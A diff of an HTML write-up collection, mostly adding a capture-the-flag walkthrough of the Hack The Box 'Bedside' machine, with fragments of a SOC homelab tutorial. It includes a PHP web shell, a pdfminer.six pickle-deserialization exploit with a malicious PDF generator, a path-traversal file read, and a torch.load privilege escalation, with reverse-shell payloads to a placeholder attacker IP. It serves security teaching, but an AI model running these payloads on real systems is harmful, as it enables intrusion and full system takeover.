+<p>Thanl you for reading. For more solutions, refer to my <a href="https://medium.com/@mudiuth">medium</a> accout.
+<strong>L0C4L_M3N</strong></p>
+<div style="break-before: page; page-break-before: always;"></div>
+<h1 id="bedside"><a class="header" href="#bedside">Bedside</a></h1>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/bedside.png" alt="bedside"><span class="img-wrapper"><img src="images/bedside/bedside.png" alt="bedside"></span></label></p>
+<p>This is a <strong>medium</strong> ranked seasonal machine. It was active for season 11 of hackthebox.</p>
+<h2 id="recon-1"><a class="header" href="#recon-1">Recon</a></h2>
+<pre><code class="language-bash">Starting Nmap 7.99 ( https://nmap.org ) at 2026-07-22 19:53 +0300
+Nmap scan report for 10.129.58.165
+Host is up (0.69s latency).
+Not shown: 997 closed tcp ports (reset)
+PORT     STATE    SERVICE VERSION
+22/tcp   open     ssh     OpenSSH 10.0p2 Debian 7+deb13u4 (protocol 2.0)
+80/tcp   open     http    Apache httpd 2.4.68
+|_http-server-header: Apache/2.4.68 (Debian)
+|_http-title: Did not follow redirect to http://bedside.htb/
+3000/tcp filtered ppp
+Service Info: Host: default; OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 99.78 seconds
+</code></pre>
+<p>After running an nmap scan, these are the details we get. We have 2 open ports and a 3rd one that’s filtered. Filtered means nmap couldn’t tell if it’s open or closed, usually because a firewall is dropping the packets rather than rejecting them outright. Worth remembering, we come back to port 3000 later once we’re in a position to check it from a different vantage point.</p>
+<p>Let’s access the webpage on port 80 and see what we can find. Below is what we get.
+<label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/firefox.png" alt="firefox"><span class="img-wrapper"><img src="images/bedside/firefox.png" alt="firefox"></span></label></p>
+<p>We can see that the machine cannot access the domain, so we edit the <code>/etc/hosts</code> file and add <code>bedside.htb</code> as shown below.
+<label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/bed_thm.png" alt="bedside.htb"><span class="img-wrapper"><img src="images/bedside/bed_thm.png" alt="bedside.htb"></span></label></p>
+<p>This step matters because <code>bedside.htb</code> isn’t a real public domain, it only resolves for us if we manually map it to the target’s IP on our own machine. The web server itself is configured to respond differently depending on what hostname the browser asks for (this is called virtual hosting), so without this entry we’d never see the real site.</p>
+<p>Now let’s try to access the page and see what we get.
+<label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/page.png" alt="page"><span class="img-wrapper"><img src="images/bedside/page.png" alt="page"></span></label></p>
+<p>We see a nice looking page. Tried to look through it but did not find anything important. Decided to run a directory enumeration using ffuf and got the following response.</p>
+<pre><code class="language-bash"> ┌──(r00t3r㉿r00t3r)-[~/myhacks/ctf/htb/Bedside]
+└─$ ffuf -w /usr/share/wordlists/dirb/common.txt -u 'http://bedside.htb/FUZZ'
+
+        /'___\  /'___\           /'___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://bedside.htb/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/wordlists/dirb/common.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+________________________________________________
+
+.hta                    [Status: 403, Size: 316, Words: 21, Lines: 10, Duration: 227ms]
+.htpasswd               [Status: 403, Size: 316, Words: 21, Lines: 10, Duration: 2441ms]
+.htaccess               [Status: 403, Size: 316, Words: 21, Lines: 10, Duration: 3440ms]
+                        [Status: 200, Size: 7189, Words: 1240, Lines: 166, Duration: 3453ms]
+index.php               [Status: 200, Size: 7189, Words: 1240, Lines: 166, Duration: 234ms]
+javascript              [Status: 301, Size: 355, Words: 21, Lines: 10, Duration: 372ms]
+server-status           [Status: 403, Size: 316, Words: 21, Lines: 10, Duration: 232ms]
+:: Progress: [4614/4614] :: Job [1/1] :: 117 req/sec :: Duration: [0:00:35] :: Errors: 0 ::
+</code></pre>
+<p>We have a <code>server-status</code> page. This is an Apache module endpoint (<code>mod_status</code>) that, when misconfigured to be publicly reachable, dumps live info about every request the server is currently handling: source IPs, requested URLs, worker states, all of it. That’s exactly the kind of leak that later tips us off to what’s happening server side during file uploads. Accessing it directly gave us a 403 here though, so it’s locked down, not open season, but worth flagging as interesting since it exists at all.</p>
+<p>We have a <code>javascript</code> directory with a redirect. Tried accessing it, it shows we don’t have access as shown below.
+<label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/javascript.png" alt="jsvs"><span class="img-wrapper"><img src="images/bedside/javascript.png" alt="jsvs"></span></label></p>
+<p>Since it’s a redirect, I’ll try to go past <code>javascript</code> and see. This is what I ran (the trailing slash you see is also a sign of a redirect or this being a directory rather than a file).
+<label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/fufpst_js.png" alt="pst js"><span class="img-wrapper"><img src="images/bedside/fufpst_js.png" alt="pst js"></span></label></p>
+<p>Well I find another directory with a redirect. Let’s try accessing it and see.
+<label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/jquery_403.png" alt="jquery"><span class="img-wrapper"><img src="images/bedside/jquery_403.png" alt="jquery"></span></label></p>
+<p>It also has the slash. Let’s try to enumerate inside it and see what we get.
+<label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/pst_jquery.png" alt="fuf"><span class="img-wrapper"><img src="images/bedside/pst_jquery.png" alt="fuf"></span></label></p>
+<p><strong>Bingo.</strong></p>
+<p>We have a 200 response and it’s a jquery file. Let’s see if we can find something useful from this. At the looks of it, it’s a legit jquery file. Let’s try to dig more, see if we can find a login page or any parameter where we can send data to the server.</p>
+<p>Well, after doing some virtual host enumeration, I found something interesting.</p>
+<pre><code class="language-bash">┌──(r00t3r㉿r00t3r)-[~/myhacks/ctf/htb/Bedside]
+└─$ ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -H "Host: FUZZ.bedside.htb" -u http://bedside.htb -fw 21
+
+        /'___\  /'___\           /'___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://bedside.htb
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+ :: Header           : Host: FUZZ.bedside.htb
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+ :: Filter           : Response words: 21
+________________________________________________
+
+research                [Status: 200, Size: 3152, Words: 313, Lines: 80, Duration: 301ms]
+:: Progress: [4989/4989] :: Job [1/1] :: 88 req/sec :: Duration: [0:00:47] :: Errors: 0 ::
+</code></pre>
+<p>We found a virtual host. Instead of fuzzing paths on <code>bedside.htb</code>, this fuzzes the <code>Host</code> header itself, looking for a completely separate site hosted on the same server and IP but reachable only under a different subdomain name. <code>research.bedside.htb</code> came back, meaning we need to add that to <code>/etc/hosts</code> too before we can reach it in a browser. Let’s test it out and see what it has.</p>
+<p>Huulala, we got something phishy.
+<label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/upload.png" alt="upload"><span class="img-wrapper"><img src="images/bedside/upload.png" alt="upload"></span></label></p>
+<h2 id="foothold"><a class="header" href="#foothold">Foothold</a></h2>
+<p>Seems like we can upload a file. Let’s see what we can really upload.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/failed_upload.png" alt="failed"><span class="img-wrapper"><img src="images/bedside/failed_upload.png" alt="failed"></span></label></p>
+<p>Well, the failed upload disclosed some information. Looks like we can source our file from anywhere. So it means if we can upload a file, then try to access it through the provided link. Unless otherwise, we might get a shell. The file I had sent was a simple python script, I just changed the extension to <code>.pdf</code>. Additionally, the site does some extension checking and it lists the extensions it expects. So let’s try to source a real shell.</p>
+<p>So when I tried to send a php shell, I had changed the extension to <code>.jpg</code> and below is what I got.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/shel.png" alt="shell"><span class="img-wrapper"><img src="images/bedside/shel.png" alt="shell"></span></label></p>
+<p>This tells us that we can actually access the file through the link. And also somehow the server will try to run the file based on the supplied extension. But the reason I’m so interested in php specifically is because of the <code>index.php</code> file that was treated as html earlier, that was a clue that told us this machine might be running some php in the backend. So in all ways, we need a php shell. Below is the shell I was trying to use.</p>
+<pre><code class="language-php">����
+&lt;form action="" method="get"&gt;
+Command: &lt;input type="text" name="cmd" /&gt;&lt;input type="submit" value="Exec" /&gt;
+&lt;/form&gt;
+Output:&lt;br /&gt;
+&lt;pre&gt;&lt;?php passthru($_REQUEST['cmd'], $result); ?&gt;&lt;/pre&gt;
+</code></pre>
+<p>The gibberish you see is just some raw bytes meant to make the server think this is indeed an image (basically faking a file’s magic bytes, the small binary signature at the start of a file that tools use to identify its real type, since some upload filters check that instead of trusting the extension). We also realise the actual file content isn’t checked, all the server seems to verify is maybe the first line and the extension.</p>
+<p>I also tried to send a php shell script from pentestmonkey. I zipped the file using the following command <code>zip php-reverse-shell.zip php-reverse-shell.php</code> and then uploaded the <code>.zip</code> file since it’s allowed. So when I tried to access the <code>.php</code> file, I was getting a forbidden page as you can see below.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/forbidden_shell.png" alt="forbidden"><span class="img-wrapper"><img src="images/bedside/forbidden_shell.png" alt="forbidden"></span></label></p>
+<p>This tells us something. Because when we try to access the <code>.zip</code> file itself, this is what we get.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/notfound.png" alt="notfound"><span class="img-wrapper"><img src="images/bedside/notfound.png" alt="notfound"></span></label></p>
+<p>You see, this is giving us a not found. So I think that when we upload a zipped file, it gets automatically unzipped by the apache server (remember we already know it’s apache from the nmap scan) and then the resulting files are stored somewhere with limited privileges. One last test to confirm I’m right: I zipped a different image and uploaded it as a <code>.zip</code> file, then tried to access it. Since it was a <code>.jpg</code> file, my assumption is that it got extracted fine but perhaps deleted afterward or blocked on access. Let’s try to zip a file but this time put it inside a folder within the zip, and see. Because if it gets extracted preserving that folder structure, we should be able to access it from a nested path instead.</p>
+<p>Well, according to my findings, the server unzips a file and disregards any folder structure inside the zip, it just saves the file straight into that same upload folder. So I decided to use burpsuite and try to intercept the traffic as I’m uploading files. I got a very interesting header in the response.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/pdfminer.png" alt="pdfminer"><span class="img-wrapper"><img src="images/bedside/pdfminer.png" alt="pdfminer"></span></label></p>
+<p>The server is using a python function to process the pdf that’s sent to it. After making some research, I found out that the <code>pdfminer.six</code> library in use has a <a href="https://github.com/pdfminer/pdfminer.six/security/advisories/GHSA-wf5f-4jwr-ppcp">known vulnerability</a>.</p>
+<p>The vulnerability comes down to how <code>pdfminer.six</code> handles a specific internal caching mechanism. <code>pdfminer.six</code> ships with a set of pre-generated CMap files (character mapping tables used for interpreting text encodings inside a PDF, they live in a <code>cmap</code> folder as part of the library itself). To avoid re-parsing those every time, the library caches them to disk as <code>.pickle.gz</code> files and loads them back with Python’s <code>pickle.loads()</code> when needed.</p>
+<p>Here’s the actual bug: the function responsible for this, <code>CMapDB._load_data()</code>, builds the path to that cache file using a name taken from the PDF’s own font <code>Encoding</code> field, and it doesn’t properly restrict that name to the intended <code>cmap</code> folder. If you know how the path gets built, you can supply a PDF where the font encoding name is actually a full absolute path pointing somewhere else entirely, like directly at a file you already uploaded. Since <code>pickle.loads()</code> doesn’t just restore data, it can be made to execute arbitrary code the moment it deserializes a maliciously crafted object (more on exactly how that works in the privesc section further down, same core trick shows up twice in this box). So a malicious PDF can point pdfminer at a pickle file we control, and the moment the server tries to “parse” our PDF, it unpickles our payload and runs whatever we put in it.</p>
+<p>So below is my python script that created the malicious pickle file.</p>
+<pre><code class="language-python">import pickle
+import gzip
+import os
+
+class EvilPayload:
+    def __reduce__(self):
+        cmd = "bash -c 'bash -i &gt;&amp; /dev/tcp/&lt;IP_Address&gt;/4444 0&gt;&amp;1'"
+        return (os.system, (cmd, ))
+
+payload = EvilPayload()
+
+with gzip.open("evil.pickle.gz", "wb") as f:
+    pickle.dump(payload, f)
+
+print("evil.pickle.gz created successfully")
+</code></pre>
+<p><code>__reduce__</code> is the actual mechanism that makes this dangerous. When Python pickles an object, it normally just serializes its data. But if a class defines <code>__reduce__</code>, pickle instead stores instructions for how to <em>rebuild</em> that object, specifically a callable and a tuple of arguments to call it with. The catch is that unpickling doesn’t just read this instruction, it actually executes it, calling that function with those arguments as part of reconstructing the object. So here, <code>__reduce__</code> tells pickle “to rebuild me, just call <code>os.system(cmd)</code>”, and the moment anything unpickles this file, our shell command fires. There is no legitimate reason this behavior exists other than flexibility for complex objects, but it makes unpickling untrusted data equivalent to remote code execution by design.</p>
+<p>After writing this, upload the evil file created, then generate the malicious PDF file with this code (this is adapted from the proof of concept that was posted publicly for this CVE).</p>
+<pre><code class="language-python">#!/usr/bin/env python3
+
+# The encoding path tells pdfminer where to find the pickle file
+# pdfminer appends .pickle.gz automatically, so we omit that suffix
+# The leading / makes os.path.join() treat this as absolute, bypassing the base dir
+
+pickle_path = "/var/www/research.bedside.htb/uploads/evil"
+
+# PDF spec encodes / as #2F in name objects
+encoded_path = pickle_path.replace("/", "#2F")
+
+pdf_content = f"""%PDF-1.4
+1 0 obj
+&lt;&lt; /Type /Catalog /Pages 2 0 R &gt;&gt;
+endobj
+
+2 0 obj
+&lt;&lt; /Type /Pages /Kids [3 0 R] /Count 1 &gt;&gt;
+endobj
+
+3 0 obj
+&lt;&lt; /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] /Resources &lt;&lt; /Font &lt;&lt; /F1 4 0 R &gt;&gt; &gt;&gt; &gt;&gt;
+endobj
+
+4 0 obj
+&lt;&lt; /Type /Font /Subtype /Type0 /BaseFont /Evil-Identity-H /Encoding /{encoded_path} /DescendantFonts [5 0 R] &gt;&gt;
+endobj
+
+5 0 obj
+&lt;&lt; /Type /Font /Subtype /CIDFontType2 /BaseFont /Evil /CIDSystemInfo &lt;&lt; /Registry (Adobe) /Ordering (Identity) /Supplement 0 &gt;&gt; /DW 1000 &gt;&gt;
+endobj
+
+xref
+0 6
+0000000000 65535 f
+0000000009 00000 n
+0000000058 00000 n
+0000000115 00000 n
+0000000266 00000 n
+0000000398 00000 n
+
+trailer
+&lt;&lt; /Size 6 /Root 1 0 R &gt;&gt;
+startxref
+556
+%%EOF"""
+
+with open("malicious.pdf", "w") as f:
+    f.write(pdf_content)
+
+print("malicious.pdf created successfully")
+</code></pre>
+<p>A quick word on why this specific PDF structure works: a PDF file is really just a collection of numbered objects referencing each other. Object 4 here defines a font, and instead of pointing its <code>/Encoding</code> at a normal, known encoding name (like <code>Identity-H</code>, which is what a real PDF would use), we point it at our crafted path. The <code>#2F</code> encoding is how the PDF spec represents a literal <code>/</code> character inside a name object (since a bare <code>/</code> would otherwise be interpreted as the start of a new name), so <code>#2F</code> sequences reconstruct our full absolute path once decoded. When pdfminer processes this font while parsing the page, it takes that name literally, builds a file path from it, and calls <code>pickle.loads()</code> on whatever it finds there, which is our uploaded payload.</p>
+<p>After that, create a listening port using the <code>nc</code> command as shown below.</p>
+<pre><code class="language-bash">nc -lnvp 4444
+</code></pre>
+<p>The moment you upload the pdf file, you’ll have a shell reporting back to your open port as shown below.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/rce.png" alt="rce"><span class="img-wrapper"><img src="images/bedside/rce.png" alt="rce"></span></label></p>
+<p>As you can see, we finally have remote code execution. So let’s look for how to get the first flag.</p>
+<h2 id="container-escape"><a class="header" href="#container-escape">Container escape</a></h2>
+<p>As I was looking for info, I found a folder that belongs to our current user.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/access.png" alt="access"><span class="img-wrapper"><img src="images/bedside/access.png" alt="access"></span></label></p>
+<p>Let’s take a look at what might be there. It was not really revealing a lot. But with more findings, I confirmed we were inside a docker container (checking things like <code>/.dockerenv</code> or <code>/proc/1/cgroup</code> is the usual tell for this, they reveal the containerized environment even when the shell itself looks like a normal Linux box).</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/docker.png" alt="docker"><span class="img-wrapper"><img src="images/bedside/docker.png" alt="docker"></span></label></p>
+<p>So we have to look for ways of escalating out of it. After some research, I found out about a tool called <a href="https://github.com/cdk-team/CDK/releases/latest/download/cdk_linux_amd64">cdk</a>. This is a container-focused penetration testing tool built specifically to answer “I have a shell inside a container, now what?” It checks things like enabled capabilities, unusual mounts, whether the container shares namespaces with the host, and whether the docker socket is exposed, and it even bundles some automated exploit modules for common misconfigurations it finds.</p>
+<p>So I had to get it onto the target through curl as shown below.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/cdk.png" alt="cdk"><span class="img-wrapper"><img src="images/bedside/cdk.png" alt="cdk"></span></label></p>
+<p>As you can see, then I ran it with <code>evaluate</code> (its read-only recon mode, checks everything without trying to exploit anything yet) and got some really good information here. The docker container was running on a shared namespace with the host. Namespaces are the actual isolation mechanism that makes a container feel like its own separate machine, normally a container gets its own private view of processes, network interfaces, and mounts, walled off from the host. When that isolation is turned off for a given namespace, whatever’s inside the container is no longer sandboxed from that specific resource. Here, the network namespace specifically was shared, meaning the container’s “localhost” is literally the same localhost as the underlying host machine.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/namespace.png" alt="namespace"><span class="img-wrapper"><img src="images/bedside/namespace.png" alt="namespace"></span></label></p>
+<p>Remember the nmap scan we ran earlier, we had a filtered port 3000. Let’s first confirm this. In the <code>/tmp</code> folder, I found a port scanning bash script. So let’s try to run it and see what it gives us.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/port_scan.png" alt="port"><span class="img-wrapper"><img src="images/bedside/port_scan.png" alt="port"></span></label></p>
+<p>As you can see, we have 3 open ports and port 3000 is part of it. This makes sense now, nmap saw it as filtered from the outside because it’s genuinely not exposed externally, it only exists on the host’s internal loopback interface. We only get to see it because the container shares that same loopback with the host, thanks to the namespace situation we just found. Let’s see what service is running on port 3000. So let’s try to curl and see what we get. I ran the command:</p>
+<pre><code class="language-bash">curl -i localhost:3000
+</code></pre>
+<p>The <code>-i</code> flag helps me see the status code, useful for confirming what’s actually responding. The information I got back was good enough, look at the tail of the output.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/built.png" alt="built"><span class="img-wrapper"><img src="images/bedside/built.png" alt="built"></span></label></p>
+<p>Built with <code>esm.sh/x</code>. What is esm.sh? I made some research about it and found out this specific dev-mode tooling has a local file inclusion (LFI) vulnerability, one that lets an attacker read arbitrary files off the server’s filesystem by abusing how its dev server resolves file paths for hot reloading and module serving. After knowing that, I had to exploit it as shown below.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/passwd.png" alt="file inclusion"><span class="img-wrapper"><img src="images/bedside/passwd.png" alt="file inclusion"></span></label></p>
+<p>As you can see, I had to first run the actual command, but curl usually normalizes paths before it sends requests, meaning it silently collapses <code>../../</code> sequences on its own before the request ever leaves your machine, which quietly defeats traversal attempts even when your payload is technically correct. I then used the <code>--path-as-is</code> flag so curl sends the path exactly as typed instead of cleaning it up first. I successfully got through. As you can see, we have the different accounts’ information, but the most important one is the developer account.</p>
+<p>That account matters here for a couple of concrete reasons worth spelling out rather than leaving as an exercise: it’s UID 1000, meaning it’s the first regular human user created on the box (system/service accounts are typically much lower UIDs), and it has <code>/bin/bash</code> as its shell rather than something like <code>/usr/sbin/nologin</code>, meaning it’s meant to actually be logged into interactively. Put together, that’s a strong signal this is the “real” account with meaningful privileges on the host, as opposed to a throwaway service account, which is exactly why it becomes our next target.</p>
+<p>So let’s see if we can access the home directory.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/rsa.png" alt="rsa"><span class="img-wrapper"><img src="images/bedside/rsa.png" alt="rsa"></span></label></p>
+<p>The <code>~/.ssh/id_rsa</code> file usually stores the private SSH key for a user’s account. We tried our luck and turns out I was lucky enough to find this. So I had to SSH into the machine as developer.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/user.png" alt="user"><span class="img-wrapper"><img src="images/bedside/user.png" alt="user"></span></label></p>
+<p>The first attempt had refused and then I remembered that SSH is picky, it won’t accept a private key file that’s world or group readable. Hence the <code>chmod 600</code> command. This is a deliberate SSH security behavior, not a bug, it refuses to use identity files with loose permissions because a private key readable by other local users defeats the purpose of it being private.</p>
+<p>The user flag is in the user’s home directory.</p>
+<h2 id="privilege-escalation-to-root"><a class="header" href="#privilege-escalation-to-root">Privilege escalation to root</a></h2>
+<p>After submitting the user flag, we had to start looking for the root flag, so we started looking for privilege escalation paths. Found something when I ran the <code>sudo -l</code> command to see my permissions.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/sudo.png" alt="sudo"><span class="img-wrapper"><img src="images/bedside/sudo.png" alt="sudo"></span></label></p>
+<p>So we can run this file with sudo, and critically it’s a <code>NOPASSWD</code> entry, meaning we can execute it as root without ever supplying developer’s password. Let’s see what the file has.</p>
+<p>So good that we had reading privileges to the file, but we didn’t have write privileges so we could not directly change it. We then had to go through the code and see what it does and how to take advantage of it. Interesting find.</p>
+<p>So the code had a vulnerability where it was accepting a pickle file from an untrusted source without any validation. It also had python’s <code>weights_only</code> flag disabled as shown below. This flag exists specifically as a safety mechanism in newer PyTorch versions, when enabled (the modern default), <code>torch.load()</code> restricts what kinds of objects can be reconstructed during loading, blocking exactly this class of attack. Explicitly setting <code>weights_only=False</code> opts back into full, unrestricted pickle deserialization, meaning the code fully trusts that whatever binary gets handed to it is safe, which it obviously isn’t once an attacker controls that file. We’ll keep our focus on the “Checkpoint loading (MONAI-compatible callable form)” section below.</p>
+<pre><code class="language-python"> latest_ckpt = find_latest_checkpoint(CHECKPOINT_DIR)
+    start_epoch = 0
+    if latest_ckpt:
+        logger.info(f"Found checkpoint {latest_ckpt}, loading with CheckpointLoader (callable mode)...")
+        loader = CheckpointLoader(
+            load_path=str(latest_ckpt),
+            load_dict={"model": model, "optimizer": optimizer},
+            map_location=DEVICE
+        )
+
+        # Minimal mock engine for MONAI handler compatibility
+        class MockEngine:
+            def __init__(self):
+                self.state = type("State", (), {})()
+                self.state.max_epochs = None
+                self.state.epoch = 0
+
+        engine = MockEngine()
+        loader(engine)  # invoke the handler directly
+
+        # Retrieve saved epoch if available
+        if hasattr(engine.state, "epoch") and engine.state.epoch:
+            start_epoch = engine.state.epoch
+        elif hasattr(loader, "loaded_objects") and "epoch" in loader.loaded_objects:
+            start_epoch = loader.loaded_objects["epoch"]
+
+        logger.info(f"Resuming from epoch {start_epoch}")
+
+    writer = SummaryWriter(log_dir=str(LOGS_DIR / datetime.now().strftime("%Y%m%d-%H%M%S")))
+</code></pre>
+<p>I’ll assume you’ve gone through the whole code by this point, or at least have access to it. Simplified down, the script looks for the most recently modified <code>.pt</code> file (a PyTorch checkpoint) inside a <code>checkpoints</code> folder and loads it through MONAI’s <code>CheckpointLoader</code>, which internally calls <code>torch.load()</code> on it, without checking who created that file or whether it’s trustworthy. This is dangerous because the script runs with root privileges via that sudo rule we found. Since we have the ability to run this script as root through sudo, this is exactly what we need to exploit.</p>
+<p>One thing worth being precise about: the script doesn’t just pick the newest file, it also needs at least one loadable image sitting in either the <code>processed/</code> or <code>staging/</code> datastore folders first, since it builds a small model based on that image’s shape before it ever gets to the checkpoint loading step. If nothing usable is found there, the script errors out early and never reaches the vulnerable part at all. So the checkpoint being malicious isn’t enough on its own, the earlier pipeline needs to succeed first, or the process dies before your payload is ever touched. Since we control the <code>datawrangler</code> account, which is the user that has write access to the <code>/datastore/</code> directory (the same mount both the container and host share), this works entirely in our favor for both parts.</p>
+<p>So I first created a real image, got it from the attack box, and loaded it into the <code>processed/</code> directory. Then after that I created my pickle binary using this command.</p>
+<pre><code class="language-python">python3 -c "
+import torch, os
+class Payload:
+    def __reduce__(self):
+        cmd = 'bash -c \"bash -i &gt;&amp; /dev/tcp/&lt;attack_IP&gt;/6666 0&gt;&amp;1\"'
+        return (os.system, (cmd,))
+torch.save(Payload(), 'evil.pt')
+"
+</code></pre>
+<p>This is the exact same <code>__reduce__</code> trick from the initial foothold, just repackaged as a <code>.pt</code> file instead of a <code>.pickle.gz</code>, since that’s the extension and loading mechanism this particular script expects. <code>torch.save()</code> is really just PyTorch’s own wrapper around pickling, so the underlying exploit primitive is identical, we’re just handing it to a different consumer this time.</p>
+<p>I ran this code on my local machine because neither of the shells I had access to had the <code>torch</code> module installed. So I had to install it locally, because <code>torch.load()</code> expects its own specific file header (a “magic number” it checks for) when deserializing, which plain <code>pickle.dump()</code> alone won’t produce correctly. Try writing the payload with plain <code>pickle</code> instead of <code>torch.save()</code> and you’ll see exactly what I mean, <code>torch.load()</code> will refuse it with an “invalid magic number” error before it even gets to the unpickling step.</p>
+<p>I served the file to the <code>datawrangler</code> shell from my local machine using curl, as shown below.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/datastore.png" alt="data"><span class="img-wrapper"><img src="images/bedside/datastore.png" alt="data"></span></label></p>
+<p>So after that, the file has to be saved in the <code>checkpoints/</code> directory, because that’s the exact path the script scans. After ensuring everything is set:</p>
+<ul>
+<li>a real image sitting in the <code>processed/</code> folder</li>
+<li>the <code>evil.pt</code> file sitting in the <code>checkpoints/</code> directory</li>
+<li>netcat listening on port 6666 on our local machine</li>
+</ul>
+<p>then execute the script with <code>sudo /usr/bin/python3 /opt/trainer/bedside_trainer.py</code>, you’ll then see a root shell connect back to your machine.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bedside/root.png" alt="root"><span class="img-wrapper"><img src="images/bedside/root.png" alt="root"></span></label></p>
+<p>And finally you can supply the root flag.</p>
+<p>Thank you, I hope you enjoyed this.</p>
+<div style="break-before: page; page-break-before: always;"></div>
 <h1 id="soc-lab-101"><a href="#soc-lab-101" class="header">SOC Lab 101</a></h1>
 <h2 id="security-operations-center-homelab-101"><a class="header" href="#security-operations-center-homelab-101">Security Operations Center Homelab 101</a></h2>
 <p>The goal of this lab is to build a functional SOC environment from scratch. Here is what we are working with:</p>
@@ -243,13 +1056,13 @@ sudo apt install mysql-server python3 python3-pip
 pip3 install flask mysql-connector-python
 </code></pre>
 <p>You will likely hit an error at the <code>pip3</code> step as shown below.</p>
-<p><img src="images/soc/pip3%20error.png" alt="pip3 error"></p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/soc/pip3%20error.png" alt="pip3 error"><span class="img-wrapper"><img src="images/soc/pip3%20error.png" alt="pip3 error"></span></label></p>
 <p>This is caused by <strong>PEP 668</strong>, a Python enhancement proposal adopted by Debian and Ubuntu to prevent pip from modifying system-managed packages. The fix is to use a virtual environment instead.</p>
 <pre><code class="language-bash">python3 -m venv mysql_db
 source mysql_db/bin/activate
 </code></pre>
 <p>Once activated, your terminal prompt will change to show you are inside the virtual environment.</p>
-<p><img src="images/soc/prompt_change.png" alt="prompt change"></p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/soc/prompt_change.png" alt="prompt change"><span class="img-wrapper"><img src="images/soc/prompt_change.png" alt="prompt change"></span></label></p>
 <p>Now run the pip3 command again and it will work fine.</p>
 <hr>
 <h3 id="setting-up-the-database"><a class="header" href="#setting-up-the-database">Setting Up the Database</a></h3>
@@ -587,537 +1400,20 @@ sudo tail -f /var/ossec/logs/ossec.log
 <li>Any access to <code>/etc/passwd</code> and <code>/etc/shadow</code></li>
 </ul>
 <p>Navigate to the <strong>Explore</strong> pane and open the <strong>Dashboards</strong> section.</p>
-<p><img src="images/soc/explore.png" alt="Explore section"></p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/soc/explore.png" alt="Explore section"><span class="img-wrapper"><img src="images/soc/explore.png" alt="Explore section"></span></label></p>
 <blockquote>
 <p>I am running Wazuh version 4.14 for this walkthrough.</p>
 </blockquote>
 <p>Click <strong>Create New</strong> and select the <strong>Pie Chart</strong> visualisation type.</p>
-<p><img src="images/soc/dashboard.png" alt="pie chart"></p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/soc/dashboard.png" alt="pie chart"><span class="img-wrapper"><img src="images/soc/dashboard.png" alt="pie chart"></span></label></p>
 <p>Set the data source to <strong>Wazuh Alerts</strong>. Most of the configuration happens in the left panel:</p>
 <p><strong>Metrics tab</strong>
 Set the aggregation to <strong>Count</strong> and give it a custom name. I used “Privileged Alerts” but you can name it anything meaningful.</p>
 <p><strong>Buckets tab</strong>
